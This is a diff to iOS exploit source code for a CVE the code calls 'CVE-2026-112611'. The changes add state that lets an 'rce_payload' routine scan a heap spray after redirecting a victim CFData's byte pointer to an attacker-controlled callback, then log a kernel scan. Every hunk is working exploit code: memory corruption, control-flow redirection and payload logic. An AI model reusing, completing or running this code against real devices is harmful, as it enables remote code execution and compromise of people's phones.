@@ -1,4 +1,4 @@
-// ---------------------------------------------------------------------------
+﻿// ---------------------------------------------------------------------------
 // CVE-2026-112611 - in-process aimed WRITE, ported from the public recipe
 // (natsuk1 / Rust505 / SKVLENT "entry_v545_mmap_force.c" + marksvia's measured
 // store semantics).  No daemon, no entitlement, no device-side kludges:
@@ -174,6 +174,9 @@ static volatile int       g_redirects = 0;
 // The victim CFData, so the handler can report its length at the moment the
 // redirect budget is spent (the module's own check never runs - see rce_bail).
 static volatile CFDataRef g_rce_cfd = NULL;
+// The victim's ORIGINAL byte pointer, saved before we rewrote _bytes - the
+// payload needs it to scan the spray (CFDataGetBytePtr is useless afterwards).
+static volatile uintptr_t g_rce_d0bytes = 0;
 
 // ARM64 STR decoder: immediate (integer 0x39 / SIMD-FP 0x3D / STUR 0x38) and
 // register (SIMD-FP 0x3C, option==3 && S==1 - the iOS 27 form).
@@ -482,7 +485,8 @@ static void rce_payload(void) {
         // Scan the ORIGINAL byte pointer of the victim.  CFDataGetBytePtr() is
         // useless here: we deliberately rewrote _bytes to point at our callback,
         // so it no longer describes the spray.
-        uint8_t *base = (uint8_t *)(uintptr_t)d0_bytes;
+        uint8_t *base = (uint8_t *)(uintptr_t)g_rce_d0bytes;
+        if (!base) base = (uint8_t *)&g_rce_canary;
         AvePost([NSString stringWithFormat:@"112611 RCE: kernel scan from %#llx (256 KiB)",
                   (unsigned long long)(uintptr_t)base]);
         uint64_t *w = (uint64_t *)base;
@@ -628,6 +632,7 @@ NSString *ModShading5RCE(void) {
             g_faults = 0;
             g_redirects = 0;
             g_rce_cfd = d0;
+            g_rce_d0bytes = (volatile uintptr_t)d0_bytes;
             g_rce_mode = 1;
             g_rce_target = d0_addr + len_offs[li];
             g_rce_redirected = 0; g_sig = 0; g_far = 0; g_pc = 0; g_esr = 0;
@@ -706,6 +711,7 @@ NSString *ModShading5RCE(void) {
                   (unsigned long long)g_pc]);
     }
     g_rce_cfd = d0;
+            g_rce_d0bytes = (volatile uintptr_t)d0_bytes;
     // Build the string first, then post it: the inline form above needs the
     // message-send bracket closed ("...)]);") and it is easy to get wrong.
     NSString *s4 = [NSString stringWithFormat:
